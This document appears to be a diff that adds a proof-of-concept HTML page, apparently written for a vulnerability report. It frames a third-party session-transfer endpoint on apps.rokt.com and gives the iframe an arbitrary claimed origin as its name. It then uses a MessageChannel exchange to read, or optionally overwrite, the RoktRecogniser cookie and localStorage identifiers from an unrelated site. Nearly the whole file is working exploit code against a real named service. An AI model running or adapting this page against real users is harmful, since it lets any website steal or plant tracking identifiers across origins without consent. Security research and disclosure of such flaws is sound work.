@@ -1,0 +1,28 @@
+<!doctype html><meta charset=utf-8><meta name="robots" content="noindex,nofollow"><title>PoC</title>
+<style>body{font:18px sans-serif;margin:30px}pre{background:#eee;padding:14px;font-size:17px;white-space:pre-wrap}</style>
+<h2 id=h></h2><pre id=o></pre>
+<script>
+// Unrelated web site talking to https://apps.rokt.com/wsdk/session-transfer/
+const q=new URLSearchParams(location.search),mode=q.get('mode')||'read',val=q.get('value')||'',claim=q.get('claim')||location.origin;
+const out=t=>document.getElementById('o').textContent+=t+'\n';
+document.getElementById('h').textContent='Page origin: '+location.origin+'   (mode: '+mode+')';
+const f=document.createElement('iframe');
+f.name=claim;                                   // the only "check": we tell the frame which origin to trust
+f.src='https://apps.rokt.com/wsdk/session-transfer/index.2.44490.0.html';
+f.style='width:300px;height:30px';
+out('iframe name (claimed origin): '+claim);
+let n=0;const wait={};let port;
+const call=(m,a=[])=>new Promise((r,j)=>{const id='c'+(++n);wait[id]=[r,j];port.postMessage([0,[id,m,a]])});
+addEventListener('message',async e=>{
+  if(e.source!==f.contentWindow||e.data!=='CORE::WAITING_FOR_PORT'||port)return;
+  out('frame says '+e.data+' from '+e.origin);
+  const c=new MessageChannel();port=c.port1;
+  port.onmessage=m=>{if(m.data[0]===1){const[id,er,res]=m.data[1];er?wait[id][1](er):wait[id][0](res)}};
+  f.contentWindow.postMessage('CORE::PORT_EXCHANGE','https://apps.rokt.com',[c.port2]);
+  setTimeout(()=>{if(!window.ok)out('no answer from the frame');window.done=1},4000);
+  if(mode==='write'){await call('setRoktRecognisers',[{cookies:{RoktRecogniser:val},localStorage:{RoktRecogniser:val}}]);out('wrote RoktRecogniser = '+val)}
+  const r=await call('getRoktRecognisers');window.ok=1;
+  out('READ from apps.rokt.com:\n'+JSON.stringify(r,null,2));window.done=1;
+});
+document.body.append(f);
+</script>
